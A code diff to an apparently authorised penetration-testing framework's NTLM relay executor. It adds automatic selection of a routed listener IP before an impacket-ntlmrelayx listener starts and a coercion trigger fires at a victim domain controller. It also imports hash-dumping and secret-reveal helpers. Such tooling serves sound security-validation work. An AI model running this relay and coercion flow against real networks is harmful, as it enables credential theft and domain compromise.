@@ -55,6 +55,7 @@ from typing import Any, Optional
 from ..recommend import ParamSpec, ParamValue, values
 from ..predicates import any_present
 from .. import proof
+from .. import netresolve
 from ._reveal_common import dump_hashes
 from .base import (SecretReveal, ValidationExecutor, ExecutorContext, StepRecord, RunResult,
                    redact_argv)
@@ -323,6 +324,12 @@ class NTLMRelayExecutor(ValidationExecutor):
                 cfg, relay_target, mode, classification, v["external_listener"])
             return finish_artifact(steps, gate, mutation, terminal_fact, False, [classification])
 
+        if not listener_host:
+            listener_host = netresolve.routed_listener_ip(cfg.dc_ip)
+        if not listener_host:
+            errors.append("listener_address_unavailable")
+            return finish_artifact(steps, gate, mutation, None, False, errors)
+
         # 1) start the ntlmrelayx listener (non-blocking). UNVERIFIED invocation.
         if mode == "ldap_rbcd":
             listener_argv = ["impacket-ntlmrelayx", "-t", f"ldap://{relay_target}",
@@ -359,7 +366,7 @@ class NTLMRelayExecutor(ValidationExecutor):
 
         # 2) fire the coercion trigger (synchronous) to feed the listener.
         try:
-            trig_argv = coercion_trigger_argv(method, victim_dc, listener_host or ctx.config.dc_ip, cfg)
+            trig_argv = coercion_trigger_argv(method, victim_dc, listener_host, cfg)
             res = ctx.runner.run(trig_argv, timeout=cfg.tool_timeout_s, cwd=str(out_dir))
             fired = not (res.timed_out or res.error)
             record("coerce_trigger", trig_argv, res, fired,
